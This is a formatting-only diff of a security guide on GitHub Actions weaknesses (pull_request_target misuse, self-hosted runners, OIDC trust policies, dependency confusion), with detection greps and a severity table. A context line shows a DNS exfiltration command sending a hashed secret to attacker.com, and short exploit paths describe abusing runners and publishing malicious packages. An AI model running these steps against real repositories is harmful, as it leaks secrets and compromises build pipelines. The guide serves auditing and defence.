@@ -117,9 +117,11 @@ grep -rn '\${{.*github\.event\.inputs' .github/workflows/
 ## 3. pull_request_target MISUSE (Critical)
 
 ### What It Is
+
 `pull_request_target` runs in the context of the BASE repo (has secrets) but can be tricked into checking out and running attacker code.
 
 ### Vulnerable Pattern
+
 ```yaml
 on: pull_request_target
 
@@ -134,7 +136,6 @@ jobs:
 ```
 
 ### Why It's Critical
-
 
 - `pull_request_target` has access to secrets
 - Checkout uses the PR's code
@@ -196,6 +197,7 @@ nslookup "$(printenv SECRET | md5sum | cut -c1-20).attacker.com"
 Public repos with self-hosted runners allow ANY fork to queue jobs on internal machines.
 
 ### Detection
+
 ```bash
 # In workflow files
 grep -rn 'self-hosted' .github/workflows/
@@ -205,7 +207,6 @@ grep -B5 'self-hosted' .github/workflows/*.yml | grep -E '(pull_request|push)'
 ```
 
 ### Exploit Path
-
 
 1. Fork public repo that uses self-hosted runners
 2. Open PR with malicious workflow step
@@ -231,9 +232,11 @@ jobs:
 ## 6. OIDC TOKEN THEFT / CLOUD CREDENTIAL ABUSE
 
 ### What It Is
+
 GitHub Actions can request short-lived cloud credentials via OIDC. Misconfigured trust policies allow any branch/repo to claim elevated AWS/GCP/Azure roles.
 
 ### Detection
+
 ```bash
 # Find OIDC usage
 grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azure/login' .github/workflows/
@@ -251,6 +254,7 @@ grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azu
   }
 }
 ```
+
 → Any branch in the org can assume this role.
 
 ### What to Check
@@ -278,13 +282,13 @@ uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
 
 ### Dependency Confusion Attack
 
-
 1. Find `package.json` or `requirements.txt` that references internal packages
 2. Check if the internal package name is published on npm/PyPI
 3. Publish a malicious package with a higher version number
 4. Build server installs the public (malicious) one instead
 
 ### Detection
+
 ```bash
 # Find internal package names in config files
 grep -rn '"registry"' package.json .npmrc
@@ -297,7 +301,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 ## 8. BUG CLASS TABLE
 
 | Bug | Trigger | Severity | CVSS Range |
-| -----|---------|----------|-----------|
+| ----- | --------- | ---------- | ----------- |
 | Workflow injection via PR title | `${{ github.event.pull_request.title }}` in `run:` | Critical | 9.0–10.0 |
 | `pull_request_target` + checkout | Accepts PRs from forks | Critical | 9.0–10.0 |
 | Self-hosted runner on public repo | `runs-on: self-hosted` + public repo | High | 7.5–9.0 |
@@ -389,7 +393,7 @@ CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H (Critical, 10.0)
 ## 12. TOOLS REFERENCE
 
 | Tool | Purpose | Install |
-|------|---------|---------|
+| ------ | --------- | --------- |
 | `sisakulint` | Lint GitHub Actions workflows for security issues | `bash install_tools.sh` |
 | `trufflehog` | Find secrets leaked in git history / workflow logs | `bash install_tools.sh` |
 | `gitleaks` | Scan repos for hardcoded secrets | `bash install_tools.sh` |
